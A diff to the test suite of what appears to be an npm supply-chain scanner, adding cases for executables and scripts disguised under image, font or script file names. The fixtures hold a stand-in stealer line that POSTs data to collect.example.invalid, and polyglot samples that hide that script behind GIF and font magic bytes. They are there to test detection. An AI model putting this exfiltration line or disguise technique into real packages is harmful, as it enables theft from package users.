@@ -21,6 +21,7 @@ from kitsunox.core.models import (
     VersionSnapshot,
 )
 from kitsunox.ecosystems.npm.rules.artifact import RULES as NPM_ARTIFACT_RULES
+from kitsunox.ecosystems.npm.rules.artifact import platform_package
 from kitsunox.rules.disguised import (
     MAX_FINDINGS,
     DisguisedFile,
@@ -43,6 +44,8 @@ STEALER = (
     b"https.request('https://collect.example.invalid/', { method: 'POST' }).end(data);\n"
 )
 QUIET_JS = b"const a = 1;\nmodule.exports = function add(b) { return a + b; };\n"
+# A PE program's first bytes: `MZ`, the PE header's offset at 0x3C, `PE\0\0` there.
+PE_STUB = b"MZ\x90\x00" + bytes(0x38) + (0x40).to_bytes(4, "little") + b"PE\x00\x00" + bytes(20)
 SNAP = VersionSnapshot(
     ref=PackageVersionRef(ecosystem="npm", name="kx", version="1.0.0"),
     publish=PublishInfo(),
@@ -299,13 +302,17 @@ def test_a_partial_read_s_binaries_are_checked_by_their_heads() -> None:
             omitted("fonts/a.woff", b"PK\x03\x04" + bytes(40)),
             omitted("bin/tool.node", b"\x7fELF\x02\x01\x01" + bytes(40)),  # expected there
             omitted("img/real.png", b"\x89PNG\r\n\x1a\n" + bytes(40)),
-            omitted("img/odd.png", b"MZ" + bytes(60)),  # weak magic, but known to be binary
+            omitted("img/odd.png", PE_STUB),  # weak magic, but known to be binary
+            # The PE header is past the 512 bytes kept: `MZ` in a binary head is trusted.
+            omitted("img/far.png", b"MZ" + bytes(58) + (4096).to_bytes(4, "little") + bytes(60)),
+            omitted("img/stub.png", b"MZ" + bytes(62)),  # a DOS header naming no PE header
             omitted("big.png", b"", reason="budget"),  # text past the budget: not a binary
         ),
     )
     found = sorted(run(tree))
     assert [(s, p) for s, p, _ in found] == [
         (Severity.HIGH, "assets/logo.png"),
+        (Severity.HIGH, "img/far.png"),
         (Severity.HIGH, "img/odd.png"),
         (Severity.LOW, "fonts/a.woff"),
     ]
@@ -323,7 +330,6 @@ def test_a_nul_byte_no_longer_hides_a_disguised_script(content: bytes) -> None:
     (twin,) = run({"dist/fonts/icons.woff2": STEALER})
     (probe,) = run({"dist/fonts/icons.woff2": content})
     assert probe[0] is twin[0] is Severity.HIGH
-    assert DisguisedFile.version == 2
 
 
 def test_a_mostly_unprintable_head_is_still_binary() -> None:
@@ -333,9 +339,11 @@ def test_a_mostly_unprintable_head_is_still_binary() -> None:
 
 def test_a_program_under_an_image_name_is_still_a_program() -> None:
     """PE's `MZ` is text-like, so it is trusted only for a file that looks binary."""
-    ((severity, _, why),) = run({"a.png": b"MZ\x90\x00" + bytes(60)})
+    ((severity, _, why),) = run({"a.png": PE_STUB})
     assert severity is Severity.HIGH and "Windows PE executable" in why
     assert run({"a.png": b"MZ is the name of the band.\n"}) == []
+    # Step 4 W7: a DOS header whose PE header offset doesn't hold `PE\0\0` is no program.
+    assert run({"a.png": b"MZ\x90\x00" + bytes(60)}) == []
 
 
 def test_an_asar_archive_under_a_data_name_is_no_disguise() -> None:
@@ -345,3 +353,87 @@ def test_an_asar_archive_under_a_data_name_is_no_disguise() -> None:
     assert run({"app/tools/bootstrap.bin": asar, "app/x.mjs": b"read('bootstrap.bin')"}) == []
     ((severity, _, why),) = run({"fonts/a.woff2": asar})
     assert severity is Severity.LOW and "asar archive" in why
+
+
+# Step 4 W7 (v3, decision 0033): every name is checked for a program; a magic number no longer
+# clears text.
+ELF = b"\x7fELF\x02\x01\x01" + bytes(40)
+
+
+@pytest.mark.parametrize("path", ["lib/a.js", "lib/a.txt", "assets/a.css", "data/a.bin", "a.dat"])
+def test_a_program_under_any_name_but_a_program_s_is_high(path: str) -> None:
+    ((severity, found, why),) = run({path: ELF, "index.js": QUIET_JS})
+    assert severity is Severity.HIGH and found == path
+    assert "ELF executable" in why
+    assert DisguisedFile.version == 3
+
+
+def test_a_program_s_explanation_names_its_extension() -> None:
+    ((_, _, why),) = run({"lib/a.js": ELF})
+    assert why.startswith("`lib/a.js` is named `.js`, not as a program, but it is a ELF")
+
+
+@pytest.mark.parametrize(
+    "path",
+    [
+        "build/Release/addon.node",
+        "lib/libxml2.so.2",
+        "lib/libz.so",
+        "lib/libz.dylib",
+        "bin/tool.exe",
+        "win/x.dll",
+        "dist/armuser_ffi_musl.elf",
+        "prebuilds/linux-x64/addon.bare",
+        "a/m.wasm",
+        "bin/esbuild",  # no extension: a program's own name, anywhere
+        "vendor/ripgrep/linux-x64/rg",
+        "runtime/open-computer-use",
+    ],
+)
+def test_a_program_under_a_program_s_name_is_no_disguise(path: str) -> None:
+    assert run({path: ELF}) == []
+    assert run({path: PE_STUB}) == []
+
+
+def test_a_platform_package_s_programs_may_go_by_any_name_but_a_format_s() -> None:
+    rule = DisguisedFile(platform=platform_package)
+    platform = SNAP.model_copy(update={"manifest": {"os": ["linux"], "cpu": ["x64"]}})
+    found = rule.evaluate_artifact(platform, {"bin/tool.run": ELF, "lib/a.so.x": ELF})
+    assert found == []
+    flagged = rule.evaluate_artifact(platform, {"a.png": ELF, "a.js": ELF})
+    assert sorted(f.evidence[0].path or "" for f in flagged) == ["a.js", "a.png"]
+    assert len(rule.evaluate_artifact(SNAP, {"bin/tool.run": ELF})) == 1
+
+
+def test_a_java_class_is_no_mach_o_program() -> None:
+    """`0xCAFEBABE` starts both a fat Mach-O and a Java class file; the class file's version
+    (major 52) reads as an architecture count no fat binary has."""
+    java = b"\xca\xfe\xba\xbe\x00\x00\x00\x34" + bytes(40)
+    assert run({"com/x/A.class": java, "a.png": java}) == []
+    fat = b"\xca\xfe\xba\xbe\x00\x00\x00\x02" + bytes(40)
+    ((severity, _, why),) = run({"a.png": fat})
+    assert severity is Severity.HIGH and "Mach-O" in why
+
+
+@pytest.mark.parametrize(
+    ("path", "content"),
+    [
+        ("img/a.gif", b"GIF89a=1;" + STEALER),  # GIF magic, then a script
+        ("fonts/a.woff2", b"wOF2/*" + b"*/=1;\n" + STEALER),  # a font's magic in a comment
+        ("fonts/a.ttf", b"true;\n" + STEALER),  # sfnt's `true`
+    ],
+)
+def test_a_matching_magic_number_no_longer_clears_a_script(path: str, content: bytes) -> None:
+    assert detect_format(content) is not None
+    ((severity, _, why),) = run({path: content})
+    assert severity is Severity.HIGH and "JavaScript" in why
+
+
+def test_text_that_walks_as_its_format_is_still_cleared() -> None:
+    """An uncompressed PDF reads as text; its structure ends at `%%EOF`, so it is a PDF."""
+    pdf = (
+        b"%PDF-1.4\n1 0 obj << /S /JavaScript /JS (const a = require('x'); function f() {})"
+        b" >> endobj\ntrailer << >>\n%%EOF\n"
+    )
+    assert run({"docs/a.pdf": pdf}) == []
+    assert run({"docs/a.pdf": pdf.replace(b"%%EOF", b"")}) != []
